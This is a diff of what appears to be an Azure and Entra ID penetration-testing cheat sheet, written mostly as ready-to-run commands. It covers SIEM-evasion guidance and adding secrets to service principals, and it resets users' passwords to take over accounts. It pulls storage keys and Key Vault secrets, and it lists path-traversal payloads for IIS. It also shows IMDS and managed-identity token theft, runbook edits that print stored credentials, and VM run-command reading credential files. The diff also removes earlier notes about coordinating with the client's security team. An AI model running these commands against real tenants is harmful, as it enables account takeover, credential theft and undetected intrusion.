-curl -sL https://aka.ms/InstallAzureCLIDeb | sudo bash
-```
 
 ### Login
 ```bash
 az login                          # browser-based
 az login --use-device-code        # device code flow (headless)
 az login -u <user> -p '<pass>'    # username/password (ROPC)
-az login -u <user> -p '<pass>' --allow-no-subscriptions  # account with no subscription access
+az login -u <user> -p '<pass>' --allow-no-subscriptions  # for accounts with no subscription
 ```
 
-> If password contains `!!` — bash history expansion will corrupt it. Use `set +H` before the command or escape: `\!\!`
+```powershell
+Connect-AzAccount                              # browser-based
+Connect-AzAccount -UseDeviceAuthentication     # device code
+Connect-AzAccount -Credential (Get-Credential) # username/password
+```
+
+> If the password has `!!` in it — bash history expansion will break it. Use `set +H` before the command or wrap in single quotes.
 
 ### Get Graph API token via ROPC (when az cli session won't switch accounts)
 ```bash
@@ -706,58 +1159,58 @@ TOKEN=$(curl -s -X POST "https://login.microsoftonline.com/<tenantId>/oauth2/v2.
   -d "grant_type=password&client_id=1950a258-227b-4e31-a9cf-717495945fc2&username=<user>&password=<pass>&scope=https://graph.microsoft.com/.default" \
   | python3 -c "import sys,json; print(json.load(sys.stdin)['access_token'])")
 ```
-> `client_id=1950a258-227b-4e31-a9cf-717495945fc2` is the public Microsoft Azure PowerShell app ID — use it for ROPC flow without registering your own app.
-
-> When an account has no subscription, `az cli` ignores it and keeps the previous session. Use ROPC curl flow instead to operate as that account via Graph API.
+> `client_id=1950a258-227b-4e31-a9cf-717495945fc2` — public Microsoft Azure PowerShell app ID. Use it for ROPC without registering your own app.
 
 ### Check token scopes (what the account can do)
-Decode the JWT at jwt.io or:
 ```bash
 echo $TOKEN | cut -d. -f2 | base64 -d 2>/dev/null | python3 -m json.tool | grep -E "scp|roles|wids"
 ```
-- `scp` — delegated permissions granted to the token
-- `wids` — directory role IDs assigned to the user
+- `scp` — delegated permissions
+- `wids` — directory role IDs (Global Admin = 62e90394-69f5-4237-9190-012177145e10)
 - `roles` — application permissions
 
 ### Configure & switch accounts
 ```bash
-az account list --all             # list all logged-in accounts
+az account list --all
 az account set --subscription <id>
-az account show                   # current context (= aws sts get-caller-identity)
+az account show
+```
+
+```powershell
+Get-AzContext
+Set-AzContext -Subscription <id>
+Get-AzSubscription
 ```
 
 ### Credential precedence
 1. Environment variables (`AZURE_CLIENT_ID`, `AZURE_CLIENT_SECRET`, `AZURE_TENANT_ID`)
-2. `az login` session (`~/.azure/`)
+2. `az login` / `Connect-AzAccount` session (`~/.azure/`)
 3. Managed Identity (inside Azure VM/App Service)
 
 ---
 
 ## Enumeration
 
-### Who am I?
 ```bash
 az account show
-az ad signed-in-user show         # current user details
+az ad signed-in-user show
+az account list --all
+az resource list --output table
 ```
 
-### Tenant & subscription info
-```bash
-az account list --all
-az account tenant list
+```powershell
+Get-AzContext
+Get-AzResource | Format-Table Name, ResourceType, ResourceGroupName
+Get-AzRoleAssignment  # all assignments for current user + inherited through groups
 ```
 
 ---
 
 ## SIEM Evasion — Low-Noise Enumeration
 
-In real engagements, Azure Monitor and Sentinel log all API calls. Read-only operations are low risk; write/modify operations trigger alerts.
-
 ### Low-noise (safe to run freely)
 ```
-az webapp show
-az webapp identity show
-az webapp auth show
+az webapp show / identity show / auth show
 az role assignment list
 az resource list
 az ad user list / group list
@@ -779,15 +1232,11 @@ Password resets                     ← always alerted
 New service principal creation      ← always alerted
 ```
 
-> Rule: GET = read = low noise. POST/PATCH/PUT/DELETE = write = high noise. When in doubt, check with the client whether their SOC is monitoring before running write operations.
-
-> `az webapp config appsettings list` is technically a read operation but accesses secrets — many SIEMs alert on it specifically. Always flag this to the client in the report.
+> Rule: GET = read = low noise. POST/PATCH/PUT/DELETE = write = high noise.
 
 ---
 
 ## Azure AD (Entra ID)
-
-Azure's identity layer. Equivalent to AWS IAM but also covers SSO, OAuth apps, B2B/B2C.
 
 ### Users
 ```bash
@@ -795,16 +1244,38 @@ az ad user list --output table
 az ad user show --id <upn-or-objectid>
 ```
 
+```powershell
+Get-AzADUser | Select-Object DisplayName, UserPrincipalName, Id | Format-Table
+Get-AzADUser -UserPrincipalName <upn>
+
+# dump all users to file
+Get-AzADUser | Select-Object DisplayName, UserPrincipalName | Export-Csv /tmp/users.csv
+```
+
 ### Groups
 ```bash
 az ad group list --output table
 az ad group member list --group <name-or-id>
+az ad group show --group <name-or-id>
 ```
 
-### Service Principals (= AWS Roles for apps)
+```powershell
+Get-AzADGroup | Format-Table DisplayName, Id, Description
+Get-AzADGroupMember -GroupObjectId <id>
+
+# add yourself to group (if you're owner)
+Add-AzADGroupMember -TargetGroupObjectId <group-id> -MemberObjectId <your-id>
+```
+
+### Service Principals
 ```bash
 az ad sp list --all --output table
 az ad sp show --id <appId-or-objectid>
+```
+
+```powershell
+Get-AzADServicePrincipal | Format-Table DisplayName, AppId, Id
+Get-AzADServicePrincipal -DisplayName <name>
 ```
 
 ### App Registrations
@@ -812,6 +1283,46 @@ az ad sp show --id <appId-or-objectid>
 az ad app list --all --output table
 az ad app show --id <appId>
 ```
+
+```powershell
+Get-AzADApplication | Format-Table DisplayName, AppId, Id
+
+# find apps where you're owner
+Get-AzADApplication | ForEach-Object {
+    $owners = Get-AzADApplicationOwner -ApplicationId $_.Id
+    if ($owners.UserPrincipalName -contains "<your-upn>") {
+        $_ | Select-Object DisplayName, AppId, Id
+    }
+}
+
+# owners of a specific app
+Get-AzADApplicationOwner -ApplicationId <app-id>
+```
+
+### ROADrecon
+
+Best tool for a full Entra ID dump into a local DB with a web UI you can actually navigate.
+
+```bash
+# auth via existing az cli token (preferred — avoids Microsoft blocking the request)
+AADGraph=$(az account get-access-token --resource https://graph.windows.net/ --query accessToken --output tsv)
+roadrecon auth --access-token $AADGraph
+
+# or directly with username/password (Microsoft sometimes blocks this)
+roadrecon auth -u <user> -p <pass>
+
+# collect everything
+roadrecon gather
+
+# start web UI → http://127.0.0.1:5000
+roadrecon gui
+
+# export to BloodHound
+roadrecon plugin bloodhound --neodatabase localhost -du neo4j -dp password
+```
+
+> Collects: users, groups, applications, service principals, role assignments, conditional access policies, devices.
+> In the web UI: Users → your user → "Owned objects" tab — shows everything you control.
 
 ---
 
@@ -826,147 +1337,262 @@ Controls what Azure resources an identity can access. Roles are assigned at scop
 | Contributor | Full access, cannot manage permissions |
 | Reader | Read-only |
 | User Access Administrator | Manage permissions only |
+| Key Vault Secrets User | Read secret values |
+| Key Vault Reader | Read metadata, not values |
+| Storage Blob Data Reader | Read blobs |
+| Storage Blob Data Contributor | Read/write/delete blobs |
+| Website Contributor | Manage App Service (includes Kudu access) |
 
 ### Enumeration
 ```bash
-# Current user's role assignments
 az role assignment list --assignee <upn-or-objectid> --output table
-
-# All assignments in subscription
 az role assignment list --all --output table
-
-# Role definitions
 az role definition list --output table
+
+# check what a custom role actually allows
+az role definition list --query "[?roleName=='<custom role name>']" -o json
 ```
+
+```powershell
+Get-AzRoleAssignment  # current user + inherited through groups
+Get-AzRoleAssignment -ObjectId <objectid>
+Get-AzRoleAssignment -Scope /subscriptions/<subId>/resourceGroups/<rg>
+```
+
+---
+
+## Service Principal Abuse
+
+The main lateral movement path in Azure. If you own the App Registration or have AZAppAdmin — just add your own secret and login as the SP. The SP usually has way more permissions than the user you started with.
+
+```
+Your user → AZOwner/AZAppAdmin → App Registration → Add credential → Login as SP → SP permissions
+```
+
+### Add Secret to SP (AZOwner/AZAppAdmin)
+
+```bash
+# CLI
+az ad app credential reset --id <app-id> --append
+# --append = keeps existing secrets, just adds yours on top
+
+# or capture output directly
+az ad app credential reset --id <app-id> --append \
+  | python3 -c "import sys,json; d=json.load(sys.stdin); print(d['appId'], d['password'], d['tenant'])"
+```
+
+```powershell
+# PowerShell
+$cred = New-AzADAppCredential -ApplicationId <app-id> -EndDate (Get-Date).AddYears(1)
+$cred.SecretText  # your new secret
+```
+
+### Login as Service Principal
+
+```bash
+az login --service-principal \
+  -u <appId> \
+  -p '<secret>' \
+  --tenant <tenantId>
+
+az account show  # verify
+az resource list --output table  # see what the SP can access
+```
+
+```powershell
+$sp = New-Object PSCredential("<appId>", (ConvertTo-SecureString "<secret>" -AsPlainText -Force))
+Connect-AzAccount -ServicePrincipal -Credential $sp -Tenant <tenantId>
+
+Get-AzContext
+Get-AzResource
+Get-AzRoleAssignment
+```
+
+> After logging in as SP — run `Get-AzRoleAssignment` and `Get-AzResource` to see what it has access to.
+
+---
+
+## Authentication Administrator Abuse
+
+Can reset passwords and MFA for non-privileged users. Great for taking over regular accounts that might have interesting resource access.
+
+```
+Your user → Authentication Administrator role → reset password of target user → login as them
+```
+
+```powershell
+# find non-admin users (potential targets)
+Get-AzADUser | Where-Object { $_.UserPrincipalName -notlike "*admin*" }
+
+# reset password via Graph API
+$body = @{ passwordProfile = @{ password = "NewP@ss2024!"; forceChangePasswordNextSignIn = $false } } | ConvertTo-Json
+$headers = @{ Authorization = "Bearer $TOKEN"; "Content-Type" = "application/json" }
+Invoke-RestMethod -Uri "https://graph.microsoft.com/v1.0/users/<objectId>" -Method PATCH -Headers $headers -Body $body
+
+# or via az cli
+az ad user update --id <upn> --password "NewP@ss2024!" --force-change-password-next-sign-in false
+```
+
+> **Limitation:** Authentication Administrator can't reset passwords for Global Admin, Privileged Role Admin, or another Authentication Administrator.
 
 ---
 
 ## Azure Blob Storage
 
-Equivalent to S3. Containers can be misconfigured to allow anonymous/public access.
+Equivalent to S3. Containers have three access levels:
+- **Private** — requires authentication and explicit role (Storage Blob Data Reader minimum)
+- **Blob** — anonymous read access to individual blobs (no container listing)
+- **Container** — full anonymous read including container listing
 
+### Attack vectors
+1. **Anonymous public container** — no auth required
+2. **Credentials in blobs** — config files, XML, JSON with hardcoded secrets
+3. **Overprivileged user** — Storage Blob Data Reader can download everything
+4. **SAS token leak** — Shared Access Signature in URL gives time-limited access without login
+5. **Storage Account Key** — full access, bypasses RBAC completely
+
+### Enumeration flow
 ```bash
-# List storage accounts
+# Find storage accounts
 az storage account list --output table
 
-# List containers in a storage account
-az storage container list --account-name <account> --output table
-
 # Anonymous access check (no auth)
-curl https://<account>.blob.core.windows.net/<container>?restype=container&comp=list
+curl "https://<account>.blob.core.windows.net/<container>?restype=container&comp=list"
 
-# List blobs (authenticated)
-az storage blob list --account-name <account> --container-name <container> --output table
+# List containers (authenticated via RBAC)
+az storage container list --account-name <account> --auth-mode login --output table
 
-# Download blob
-az storage blob download \
-  --account-name <account> \
-  --container-name <container> \
-  --name <blob-name> \
-  --file /tmp/<local-name>
+# List blobs
+az storage blob list --account-name <account> --container-name <container> --auth-mode login --output table
+
+# Download
+az storage blob download --account-name <account> --container-name <container> \
+  --name <file> --auth-mode login --file /tmp/<file>
 ```
 
-> Public container URL format: `https://<account>.blob.core.windows.net/<container>/<blob>`
+```powershell
+$sa = Get-AzStorageAccount -ResourceGroupName <rg> -Name <account>
+$ctx = $sa.Context
+Get-AzStorageContainer -Context $ctx
+Get-AzStorageBlob -Container <container> -Context $ctx
+Get-AzStorageBlobContent -Container <container> -Blob <file> -Destination /tmp/ -Context $ctx
+```
+
+### Storage Account Key-based access
+
+If `az storage container list --auth-mode login` → Forbidden — try with a key instead.
+
+```bash
+# get keys (requires listKeys action)
+az storage account keys list --account-name <account> --resource-group <rg>
+
+# use key to access
+az storage container list --account-name <account> --account-key <key>
+az storage blob list --account-name <account> --container-name <container> --account-key <key>
+az storage blob download --account-name <account> --container-name <container> \
+  --name <file> --account-key <key> --file /tmp/<file>
+```
+
+```powershell
+$keys = Get-AzStorageAccountKey -ResourceGroupName <rg> -Name <account>
+$ctx = New-AzStorageContext -StorageAccountName <account> -StorageAccountKey $keys[0].Value
+Get-AzStorageContainer -Context $ctx
+Get-AzStorageBlob -Container <container> -Context $ctx
+```
+
+> Storage Account Key = root access to everything in that storage account. RBAC doesn't matter at all.
+
+### Black-box container enumeration (no credentials)
+```bash
+# Brute-force common container names — 200=public, 403=private exists, 404=not exist
+for c in backup backups data files config configs dev staging prod logs scripts ssh keys secrets documents images uploads private internal archive; do
+  code=$(curl -s -o /dev/null -w "%{http_code}" "https://<account>.blob.core.windows.net/$c?restype=container&comp=list")
+  echo "$c → $code"
+done
+```
 
 ---
 
 ## Key Vault
 
-Stores secrets, keys, certificates. Equivalent to AWS Secrets Manager + KMS combined.
+SSH keys, DB passwords, certificates — everything that shouldn't be in code ends up here. Equivalent to AWS Secrets Manager + KMS combined.
 
 ```bash
-# List key vaults
 az keyvault list --output table
-
-# List secrets in vault
 az keyvault secret list --vault-name <vault> --output table
-
-# Read secret value
 az keyvault secret show --vault-name <vault> --name <secret-name>
-
-# List keys
+az keyvault secret download --vault-name <vault> --name <secret-name> --file /tmp/secret.txt
 az keyvault key list --vault-name <vault> --output table
-
-# List certificates
 az keyvault certificate list --vault-name <vault> --output table
 ```
 
-> Access requires `Key Vault Secrets User` role or legacy access policy. If Managed Identity has this role — exploit via SSRF.
+```powershell
+Get-AzKeyVault
+Get-AzKeyVaultSecret -VaultName <vault>
+Get-AzKeyVaultSecret -VaultName <vault> -Name <secret> -AsPlainText
+```
+
+> Need `Key Vault Secrets User` role (RBAC) or legacy access policy.
+> `ForbiddenByFirewall` = vault has network restrictions. Need to be inside Azure — use a VM, App Service, or Automation runbook running on a Hybrid Worker.
 
 ---
 
 ## App Service
 
-PaaS web hosting. Equivalent to Elastic Beanstalk. Has a built-in management endpoint (Kudu/SCM).
+PaaS web hosting. The Kudu/SCM endpoint is gold — it gives you a shell inside Azure, which means you bypass SQL firewall rules and can hit internal services. Always check for Managed Identity too.
 
 ### Enumeration
 ```bash
 az webapp list --output table
 az webapp config show --name <app> --resource-group <rg>
-
-# Environment variables — primary secrets target
 az webapp config appsettings list --name <app> --resource-group <rg>
-
-# Connection strings
 az webapp config connection-string list --name <app> --resource-group <rg>
+az webapp identity show --name <app> --resource-group <rg>
+```
+
+```powershell
+Get-AzWebApp | Format-Table Name, ResourceGroup, DefaultHostName
+Get-AzWebApp -Name <app> -ResourceGroupName <rg>
 ```
 
 ### Path Traversal & File Inclusion
 
 Azure App Service runs on IIS (Windows). Path traversal uses backslash `\` not forward slash `/`.
 
-**EasyAuth bypass via path traversal:**
-EasyAuth protects routes based on URL pattern matching. If a path like `/status/` is excluded from auth rules, traversal from it can bypass authentication entirely:
-```
-/                    → 401 (EasyAuth blocks)
-/status/../          → 200 (traversal bypasses auth check)
-```
-
-**File inclusion via query parameter:**
-If a parameter loads files from disk (e.g. `?status=latest` loads `status/latest.html`), it may be vulnerable to path traversal:
 ```bash
-# Windows style — backslash required for IIS
+# EasyAuth bypass
+/status/../          → 200 (traversal bypasses auth check)
+
+# File inclusion via query parameter
 ?status=..\web.config
 ?status=..\..\appsettings.json
 ?status=..\admin\login.aspx.cs
-
-# URL encoded backslash
 ?status=..%5cweb.config
-```
 
-**Why `.aspx.cs` exposes source code:**
-- `login.aspx` — IIS executes it as compiled code → returns HTML
-- `login.aspx.cs` — code-behind C# source file → IIS serves it as plain text
-- Always try `.cs` extension on any `.aspx` file found — may contain hardcoded credentials, business logic, connection strings
-
-**Depth enumeration — try multiple traversal levels:**
-```bash
-# One level up
-?status=..\appsettings.json        # File not found = wrong level
-# Two levels up
-?status=..\..\appsettings.json     # 200 = correct level
-# Three levels up
+# Depth enumeration
+?status=..\appsettings.json
+?status=..\..\appsettings.json
 ?status=..\..\..\appsettings.json
 ```
 
-**High-value target files on IIS/.NET:**
+**High-value target files:**
 ```
 web.config              → connection strings, API keys, auth config
 appsettings.json        → .NET Core config, secrets
 appsettings.Production.json
 connectionstrings.config
 *.aspx.cs               → C# source code, hardcoded credentials
-*.aspx.vb               → VB.NET source code
 Global.asax.cs          → application-level config
 ```
 
-**500 error on traversal = file found but executed:**
-If traversal returns 500 instead of file content — the app is trying to execute the file as code. Switch to non-executable file types: `.json`, `.config`, `.cs`, `.txt`
-
----
+> 500 error on traversal = file found but executed → switch to non-executable: `.json`, `.config`, `.cs`, `.txt`
 
 ### Kudu SCM endpoint
+
 Built-in management console at `https://<app>.scm.azurewebsites.net`
+
+> Website Contributor → Kudu access → shell inside Azure → SQL firewall bypass
+
 ```bash
 # File system browser
 https://<app>.scm.azurewebsites.net/api/vfs/
@@ -976,28 +1602,37 @@ https://<app>.scm.azurewebsites.net/api/processes/
 
 # Debug console (RCE if accessible)
 https://<app>.scm.azurewebsites.net/DebugConsole
+
+# All environment variables
+https://<app>.scm.azurewebsites.net/Env
+```
+
+```powershell
+# From Kudu — connect to Azure SQL (App Service IP whitelisted in SQL firewall)
+sqlcmd -S <server>.database.windows.net -d <db> -U <user> -P '<pass>' -Q "SELECT name FROM sys.tables"
+```
+
+### Deployment Credentials
+
+```bash
+# Get deployment credentials (username/password for FTP/Kudu)
+az webapp deployment list-publishing-credentials --name <app> --resource-group <rg>
+# Returns publishingUserName and publishingPassword — use for basic auth on Kudu
 ```
 
 ---
 
 ## Managed Identity + IMDS
 
-Managed Identity = AWS EC2 Instance Profile. App Service/VM gets an identity without storing credentials. Two environments — two different endpoints.
+Managed Identity = AWS EC2 Instance Profile. App Service/VM gets an identity without storing any credentials anywhere.
 
 ### How to detect Managed Identity
 ```bash
-# Via az cli
 az webapp identity show --name <app> --resource-group <rg>
-
-# Via Kudu environment page
-# Navigate to https://<app>.scm.azurewebsites.net → Environment → search IDENTITY_
-# Presence of IDENTITY_ENDPOINT and IDENTITY_HEADER = Managed Identity assigned
+# Presence of IDENTITY_ENDPOINT and IDENTITY_HEADER in Kudu Env = Managed Identity assigned
 ```
 
 ### App Service (Kudu) — IDENTITY_ENDPOINT approach
-App Service does NOT use `169.254.169.254`. It uses two environment variables available only inside the instance:
-- `IDENTITY_ENDPOINT` — URL to request token from
-- `IDENTITY_HEADER` — secret header value (CSRF protection)
 
 ```powershell
 # From Kudu Debug Console → PowerShell
@@ -1013,13 +1648,14 @@ curl -s "$IDENTITY_ENDPOINT?api-version=2019-08-01&resource=https://management.a
   -H "X-Identity-Header: $IDENTITY_HEADER"
 ```
 
-> Tokens issued here are valid for ~90 minutes. Request a new one after expiry — re-run the same command. Variables are ONLY available inside the App Service instance, not from your attacker machine.
-
 ### VM / General Azure resource — IMDS approach
 ```bash
-# Standard IMDS — works on Azure VMs
 curl -H "Metadata: true" \
   "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/"
+
+# Graph API token
+curl -H "Metadata: true" \
+  "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://graph.microsoft.com/"
 ```
 
 ### Use token to call Azure APIs
@@ -1035,39 +1671,139 @@ curl -s -H "Authorization: Bearer $TOKEN" \
 curl -H "Authorization: Bearer $TOKEN" \
   "https://<vault>.vault.azure.net/secrets?api-version=7.4"
 
-# Check token claims (wids = directory roles, oid = object ID, xms_mirid = source resource)
+# Check token claims
 echo $TOKEN | cut -d. -f2 | base64 -d 2>/dev/null | python3 -m json.tool | grep -E "wids|oid|xms_mirid|appid"
 ```
 
-### AzureHound with Managed Identity token
-Managed Identity token can authenticate AzureHound directly:
-```bash
-./azurehound -j "<token>" list -o output.json
-```
-> If resources appear in the output.json — the Managed Identity has at least Reader on those resources. Use this to confirm scope and pivot further.
+---
 
-> SSRF vector: if App Service has SSRF — make it request IDENTITY_ENDPOINT on your behalf. Extract token, use from attacker machine.
+## Automation Account
+
+Automation runs PowerShell/Python on a schedule. The interesting stuff: runbooks (read the source for creds), credentials (names visible, values not — but you can abuse the runbook to print them), variables (unencrypted ones are readable directly with Reader access), and the RunAs Service Principal (usually has Contributor somewhere).
+
+### Automation Account Enumeration
+
+```bash
+az automation account list --output table
+az automation runbook list --automation-account-name <account> --resource-group <rg> --output table
+az automation credential list --automation-account-name <account> --resource-group <rg>
+az automation variable list --automation-account-name <account> --resource-group <rg>
+```
+
+```powershell
+Get-AzAutomationAccount
+Get-AzAutomationAccount -ResourceGroupName <rg> -Name <account>
+
+# Runbooks
+Get-AzAutomationRunbook -ResourceGroupName <rg> -AutomationAccountName <account>
+
+# export runbook — read the source code for hardcoded creds
+Export-AzAutomationRunbook -ResourceGroupName <rg> -AutomationAccountName <account> -Name <runbook> -Output .
+
+# credentials — names only, passwords not readable via API
+Get-AzAutomationCredential -ResourceGroupName <rg> -AutomationAccountName <account> | Format-Table Name, CreationTime
+
+# Variables — CRITICAL: unencrypted values are readable with Reader!
+Get-AzAutomationVariable -ResourceGroupName <rg> -AutomationAccountName <account> | fl Name, Value, Description
+
+# Certificates
+Get-AzAutomationCertificate -ResourceGroupName <rg> -AutomationAccountName <account>
+```
+
+### Runbook Abuse (PrivEsc)
+
+If you have **Contributor** or higher on the Automation Account — modify the runbook to execute code as the RunAs Service Principal.
+
+```powershell
+# read credentials from runbook (if you have Contributor)
+# append to existing runbook:
+$cred = Get-AutomationPSCredential -Name <credential-name>
+$cred.GetNetworkCredential().UserName
+$cred.GetNetworkCredential().Password
+
+# or run commands as the RunAs SP
+$Conn = Get-AutomationConnection -Name AzureRunAsConnection
+Connect-AzAccount -ServicePrincipal -TenantId $Conn.TenantId -ApplicationId $Conn.ApplicationId -CertificateThumbprint $Conn.CertificateThumbprint
+# SP has its own permissions — check what it can do
+Get-AzRoleAssignment
+Get-AzResource
+```
+
+```powershell
+# update runbook content
+$content = Get-Content ./Schedule-VMStartStop.ps1 -Raw
+$content += "`n`$cred = Get-AutomationPSCredential -Name 'automate-default'`n`$cred.GetNetworkCredential().Password"
+Set-Content ./Schedule-VMStartStop.ps1 $content
+
+Import-AzAutomationRunbook -ResourceGroupName <rg> -AutomationAccountName <account> \
+  -Name <runbook> -Path ./Schedule-VMStartStop.ps1 -Type PowerShell -Force
+
+Publish-AzAutomationRunbook -ResourceGroupName <rg> -AutomationAccountName <account> -Name <runbook>
+
+Start-AzAutomationRunbook -ResourceGroupName <rg> -AutomationAccountName <account> \
+  -Name <runbook> -Parameters @{Action="Start"}
+```
+
+### Automation Variables
+
+Automation Variables come in two types:
+- **Encrypted** — value not readable via API even with Reader, only accessible inside a runbook
+- **Unencrypted** — anyone with Reader can read the value directly via `Get-AzAutomationVariable`
+
+```powershell
+# read all variables — if any unencrypted ones have secrets in them — JACKPOT
+Get-AzAutomationVariable -ResourceGroupName <rg> -AutomationAccountName <account> | fl Name, Value, Description, Encrypted
+```
+
+---
+
+## VM Run Command
+
+Contributor on a VM = you can run commands on it without SSH or RDP. Doesn't matter if the firewall blocks port 22 — this goes through the Azure agent.
+
+```bash
+az vm run-command invoke \
+  --resource-group <rg> \
+  --name <vm-name> \
+  --command-id RunShellScript \
+  --scripts "id && whoami && cat /etc/passwd"
+
+# Windows VM
+az vm run-command invoke \
+  --resource-group <rg> \
+  --name <vm-name> \
+  --command-id RunPowerShellScript \
+  --scripts "whoami; Get-LocalUser; cat C:\Users\<user>\.azure\accessTokens.json"
+```
+
+```powershell
+Invoke-AzVMRunCommand -ResourceGroupName <rg> -VMName <vm-name> \
+  -CommandId RunShellScript -ScriptString "id && cat /home/*/.bash_history"
+
+# Windows
+Invoke-AzVMRunCommand -ResourceGroupName <rg> -VMName <vm-name> \
+  -CommandId RunPowerShellScript -ScriptString "whoami; net user; Get-ChildItem C:\Users"
+```
+
+> No SSH or RDP needed — bypasses firewall/NSG completely. Does get logged in Azure Activity Log though.
 
 ---
 
 ## Azure AD Roles — What's Dangerous, What's Not
 
-Azure AD has two types of roles:
-- **Built-in roles** — standard Microsoft roles with fixed permissions
-- **Custom roles** — created by tenant admins, always read the description carefully
-
 ### High-Priority (Dangerous) Roles
 
 | Role | Why It's Dangerous |
 |------|-------------------|
-| Global Administrator | Full control over the entire tenant. Ultimate attack target |
+| Global Administrator | Full control over the entire tenant |
 | Privileged Role Administrator | Can assign any role including Global Admin |
-| Privileged Authentication Administrator | Can reset password and MFA for any user (except Global Admin). Direct path to account takeover |
-| Application Administrator | Can add credentials (secrets/certs) to any App Registration in the tenant |
-| Cloud Application Administrator | Same as App Administrator but without Application Proxy access |
+| Privileged Authentication Administrator | Can reset password and MFA for ANY user including admins |
+| Authentication Administrator | Can reset password and MFA for non-privileged users |
+| Application Administrator | Can add credentials to any App Registration |
+| Cloud Application Administrator | Same as App Administrator, no Application Proxy |
 | User Access Administrator | Can assign RBAC roles on Azure resources |
 | Owner (RBAC) | Full control over a resource including permission management |
-| Contributor (RBAC) | Full control over a resource, cannot manage permissions |
+| Contributor (RBAC) | Full control over a resource |
 
 ### Low-Priority (Less Interesting) Roles
 
@@ -1075,221 +1811,109 @@ Azure AD has two types of roles:
 |------|-------------------------|
 | Directory Readers | Reads basic directory info, no sensitive data |
 | Printer Technician | Manages printers only |
-| Attribute Definition Reader | Reads custom security attribute definitions |
-| Attribute Assignment Reader | Reads custom security attribute values |
-| Custom roles with narrow description | Read the description — if it covers only one object or process, likely not useful |
+| Attribute Definition Reader | Reads custom attribute definitions |
 
-> Rule of thumb: any role with "Admin", "Privileged", or "Access" in the name — always investigate further.
+> Rule of thumb: any role with "Admin", "Privileged", or "Access" in the name — always dig deeper.
 
 ### Attack Path Logic in BloodHound
 
-Look for chains, not individual roles:
 ```
 Your user → group → owns App → add secret to App →
 login as Service Principal → SP has dangerous role → profit
 ```
 
-Key edges that indicate an exploitation path:
-- `AZOwner` — can fully control the target object
+Key edges:
+- `AZOwner` — full control over the object
 - `AZAppAdmin` — can add credentials to an App Registration
 - `AZRunsAs` — App Registration is linked to a Service Principal
 - `AZPrivilegedAuthAdmin` — can reset password and MFA
 - `AZGlobalAdmin` — full tenant control
-- `AZAddOwner` — can add themselves as owner of an object
-- `AZAddMember` — can add themselves to a group
-
-### What to Check When You See a Missing Link Between a Group and an App
-
-If BloodHound shows a group and an App with no connection — check manually:
-1. Whether any group member is an Owner of the App Registration
-2. Whether the group has rights via a custom role at the App level
-3. Whether there is an indirect connection through another group or Service Principal
+- `AZAddOwner` — can add yourself as owner of an object
+- `AZAddMember` — can add yourself to a group
+- `AZOwns` → group → `AZHasRole` → Key Vault / Storage / etc.
 
 ---
 
 ## BloodHound (Azure AD)
 
-Visualizes attack paths in Azure AD. Equivalent to BloodHound for on-prem AD.
-
-**BloodHound methodology:**
-1. Start from your own user — click on it, inspect all outbound edges
-2. Move to groups you're a member of — what can those groups do
-3. Use pre-built queries: `Shortest Path to Global Admin`, `Principals with Privileged Roles`
-4. Pay attention to App Registrations and Service Principals — they often have excessive permissions
-5. Build the attack chain from your user toward the highest privileges
-
-**BloodHound + manual recon — how to combine:**
-- BloodHound shows relationships: who is in which group, which roles are assigned, attack paths
-- BloodHound does NOT show what resources actually contain or what a custom role specifically allows
-- Manual recon fills the gap: check role definitions, enumerate resources, read actual data
-- Workflow: BloodHound finds the "who has access to what" → manual recon finds "what is actually there"
-
-**When BloodHound shows a custom role — always check the definition:**
-```bash
-az role definition list --query "[?roleName=='<custom role name>']" -o json
-# Look at: actions, dataActions — these define exactly what the role can do
-```
-
 ```bash
 # AzureHound — collect Azure AD data
 ./azurehound -u <user> -p <pass> list --tenant <tenantId> -o output.json
 
-# Import into BloodHound CE and analyze attack paths
+# With token
+./azurehound -j "<token>" list -o output.json
 ```
 
----
-
-## Azure Blob Storage — Pentest Methodology
-
-Blob Storage is Azure's equivalent of S3. Containers have three access levels:
-- **Private** — requires authentication and explicit role (Storage Blob Data Reader minimum)
-- **Blob** — anonymous read access to individual blobs (no container listing)
-- **Container** — full anonymous read including container listing
-
-### Attack vectors
-1. **Anonymous public container** — no auth required, directly accessible via URL
-2. **Credentials in blobs** — config files, XML, JSON with hardcoded secrets
-3. **Overprivileged user** — low-priv user with Storage Blob Data Reader can download everything
-4. **SAS token leak** — Shared Access Signature in URL gives time-limited access without login
-
-### Enumeration flow
-```bash
-# Step 1 — find storage accounts in scope
-az storage account list --output table
-
-# Step 2 — check anonymous access (no auth)
-curl "https://<account>.blob.core.windows.net/<container>?restype=container&comp=list"
-
-# Step 3 — list containers (authenticated)
-az storage container list --account-name <account> --auth-mode login --output table
-
-# Step 4 — list all blobs in container
-az storage blob list --account-name <account> --container-name <container> --auth-mode login --output table
-
-# Step 5 — download interesting files
-az storage blob download --account-name <account> --container-name <container> \
-  --name <file> --auth-mode login --file /tmp/<file>
-```
-
-### Black-box container enumeration (no credentials)
-```bash
-# Check if account-level anonymous listing is enabled
-curl -s "https://<account>.blob.core.windows.net/?comp=list"
-
-# Brute-force common container names
-for c in backup backups data files config configs dev staging prod logs scripts ssh keys secrets documents images uploads private internal archive; do
-  code=$(curl -s -o /dev/null -w "%{http_code}" "https://<account>.blob.core.windows.net/$c?restype=container&comp=list")
-  echo "$c → $code"
-done
-# 200 = public container, 403 = exists but private, 404 = does not exist
-```
-
-### What to look for in downloaded files
-- Plaintext passwords, connection strings
-- API keys, tokens, certificates
-- Internal IP addresses, hostnames
-- SSH private keys
+**BloodHound methodology:**
+1. Start from your own user → inspect all outbound edges
+2. Check groups you're a member of — what can those groups do
+3. Pre-built queries: `Shortest Path to Global Admin`, `Principals with Privileged Roles`
+4. App Registrations and Service Principals — usually have way more permissions than they should
+5. Build the attack chain from your user toward the highest privileges
 
 ---
 
 ## Azure Table Storage
 
-NoSQL key-value storage. Often used for structured data — customer lists, logs, config records. Separate from Blob Storage — requires different roles and commands.
-
-Required role: `Microsoft.Storage/storageAccounts/tableServices/tables/entities/read` — often assigned via custom roles. Check custom role definitions carefully, they may grant table access without obvious naming.
+NoSQL key-value storage. Often used for structured data — customer lists, logs, config records.
 
 ```bash
-# List tables in storage account
 az storage table list --account-name <account> --auth-mode login --output table
-
-# Read all entities from a table
 az storage entity query --account-name <account> --table-name <table> --auth-mode login
-
-# Filter entities
 az storage entity query --account-name <account> --table-name <table> \
   --filter "PartitionKey eq '<value>'" --auth-mode login
 ```
 
